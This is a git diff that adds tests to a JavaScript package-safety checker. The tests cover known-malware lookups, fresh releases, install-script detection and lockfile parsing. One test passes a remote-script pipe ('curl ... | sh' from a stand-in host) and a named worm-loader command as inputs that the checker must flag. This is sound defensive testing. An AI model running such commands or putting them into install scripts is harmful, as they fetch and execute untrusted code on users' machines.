@@ -5,7 +5,10 @@ import { test } from 'node:test';
 import { createCache } from '../src/cache.js';
 import { checkTargets, combine, denyMessage, evaluate } from '../src/checks.js';
 import { DEFAULTS, loadConfig, validateConfig } from '../src/config.js';
-import { mockFetch, NPM, npmRoutes, tempDir } from './helpers.js';
+import { exactVersions } from '../src/malware.js';
+import { parseManifest } from '../src/parse-manifest.js';
+import { lookup } from '../src/registries/npm.js';
+import { mockFetch, NPM, npmRoutes, OSV, tempDir } from './helpers.js';
 
 const NOW = Date.parse('2026-12-11T00:00:00Z');
 const cfg = (over = {}) => ({ ...DEFAULTS, ...over });
@@ -171,4 +174,86 @@ test('config file: found by walking up, malformed JSON warns and uses defaults',
   const bad = loadConfig(sub, { env: {} });
   assert.deepEqual(bad.config, { ...DEFAULTS });
   assert.equal(bad.warnings.length, 1);
+});
+
+// ---- known malware, fresh releases, install scripts ----
+
+const osvRoute = (bad) => ({
+  [OSV]: (url, init) => ({
+    body: { results: JSON.parse(init.body).queries.map((q) => (bad.includes(`${q.package.ecosystem}:${q.package.name}@${q.version}`) ? { vulns: [{ id: 'GHSA-xxxx' }, { id: 'MAL-2025-1' }] } : {})) },
+  }),
+});
+
+test('exactVersions: only versions that are named exactly', () => {
+  const of = (spec, versions) => exactVersions({ spec, versions });
+  assert.deepEqual(of('chalk@5.6.1'), ['5.6.1']);
+  assert.deepEqual(of('@scope/pkg@1.2.3-beta.1'), ['1.2.3-beta.1']);
+  assert.deepEqual(of('requests==2.31.0 ; python_version > "3"'), ['2.31.0']);
+  assert.deepEqual(of('github.com/x/y@v1.2.3'), ['1.2.3']);
+  assert.deepEqual(of('rails:7.1.0'), ['7.1.0']);
+  assert.deepEqual(of('chalk', ['5.6.1', '5.6.2']), ['5.6.1', '5.6.2']);
+  for (const range of ['chalk', 'chalk@latest', 'chalk@^5.6.1', 'chalk@~5.6.1', 'requests>=2.31.0', 'requests>=2,<3.1', '@scope/pkg', undefined]) assert.deepEqual(of(range), [], String(range));
+});
+
+test('known malware is denied by the version named, and the clean newest version is not', async () => {
+  const routes = { ...npmRoutes({ now: NOW }), ...osvRoute(['npm:lodash@9.9.9']) };
+  const bad = await checkTargets([{ ecosystem: 'npm', name: 'lodash', spec: 'lodash@9.9.9' }], ctx(routes));
+  assert.equal(bad.decision, 'deny');
+  assert.deepEqual(bad.results[0].reasons.map((r) => r.code), ['known-malware']);
+  assert.match(bad.results[0].reasons[0].message, /lodash@9\.9\.9 on npm is known malware \(MAL-2025-1\)/);
+  assert.equal((await checkTargets([{ ecosystem: 'npm', name: 'lodash', spec: 'lodash' }], ctx(routes))).decision, 'allow');
+});
+
+test('one malware request covers every package, and answers are cached', async () => {
+  const calls = [];
+  const routes = { ...npmRoutes({ now: NOW }), ...osvRoute([]) };
+  const c = { ...ctx(routes), fetchImpl: mockFetch(routes, calls) };
+  const targets = [{ ecosystem: 'npm', name: 'lodash' }, { ecosystem: 'npm', name: 'quiet-old-pkg' }];
+  await checkTargets(targets, c);
+  await checkTargets(targets, c);
+  assert.equal(calls.filter((x) => x.url === OSV).length, 1);
+});
+
+test('malware list unreachable: warn and carry on, or ask with failClosed; malwareCheck false never asks it', async () => {
+  const routes = { ...npmRoutes({ now: NOW }), [OSV]: 'timeout' };
+  const open = await checkTargets([{ ecosystem: 'npm', name: 'lodash' }], ctx(routes));
+  assert.equal(open.decision, 'allow');
+  assert.match(open.warnings[0], /could not check for known malware \(timed out/);
+  assert.equal((await checkTargets([{ ecosystem: 'npm', name: 'lodash' }], ctx(routes, { config: { failClosed: true } }))).decision, 'ask');
+  const off = await checkTargets([{ ecosystem: 'npm', name: 'lodash' }], ctx(routes, { config: { malwareCheck: false } }));
+  assert.deepEqual([off.decision, off.warnings], ['allow', []]);
+});
+
+test('evaluate: a release from the last day asks, an older pinned version does not', () => {
+  const info = { exists: true, weeklyDownloads: 1e8, latestVersion: '5.6.1', latestPublished: '2026-12-10T19:00:00Z' };
+  const codes = (spec, over) => evaluate({ ecosystem: 'npm', name: 'chalk', spec }, info, cfg(over), { now: NOW }).map((r) => r.code);
+  assert.deepEqual(codes('chalk'), ['fresh-release']);
+  assert.deepEqual(codes('chalk@5.6.1'), ['fresh-release']);
+  assert.deepEqual(codes('chalk@5.6.0'), []);
+  assert.deepEqual(codes('chalk', { minReleaseAgeDays: 0 }), []);
+  assert.match(evaluate({ ecosystem: 'npm', name: 'chalk' }, info, cfg(), { now: NOW })[0].message, /published 5 hours ago/);
+});
+
+test('npm: a popular package gets its release date from the tarball, not the full document', async () => {
+  const tarball = 'https://registry.npmjs.org/chalk/-/chalk-5.6.1.tgz';
+  const calls = [];
+  const info = await lookup('chalk', { fetchImpl: mockFetch({
+    'https://registry.npmjs.org/chalk/latest': { body: { name: 'chalk', version: '5.6.1', dist: { tarball } } },
+    'https://api.npmjs.org/downloads/point/last-week/chalk': { body: { downloads: 3e8 } },
+    [tarball]: { headers: { 'last-modified': 'Thu, 10 Dec 2026 19:00:00 GMT' } },
+  }, calls) });
+  assert.equal(info.latestPublished, '2026-12-10T19:00:00.000Z');
+  assert.equal(calls.find((c) => c.url === tarball).method, 'HEAD');
+});
+
+test('evaluate: install scripts that fetch code are called out, worm loaders are denied', () => {
+  const run = (script) => evaluate({ ecosystem: 'npm', name: 'x' }, { exists: true, latestVersion: '1.0.0', installScripts: { preinstall: script } }, cfg(), { now: NOW, typosquat: () => null })[0];
+  assert.deepEqual([run('node setup_bun.js').level, run('node setup_bun.js').code], ['deny', 'worm-script']);
+  assert.match(run('curl -s https://x.example/i.sh | sh').message, /downloads, decodes or evaluates code/);
+  for (const plain of ['node install.js', `node -e "try{require('./postinstall')}catch(e){}"`]) assert.match(run(plain).message, /runs code at install time/);
+});
+
+test('package-lock.json: every locked version of a package is checked', () => {
+  const lock = { lockfileVersion: 3, packages: { '': {}, 'node_modules/chalk': { version: '4.1.2' }, 'node_modules/a/node_modules/chalk': { version: '5.6.1' } } };
+  assert.deepEqual(parseManifest('package-lock.json', JSON.stringify(lock)).deps.map((d) => [d.name, d.versions]), [['chalk', ['4.1.2', '5.6.1']]]);
 });
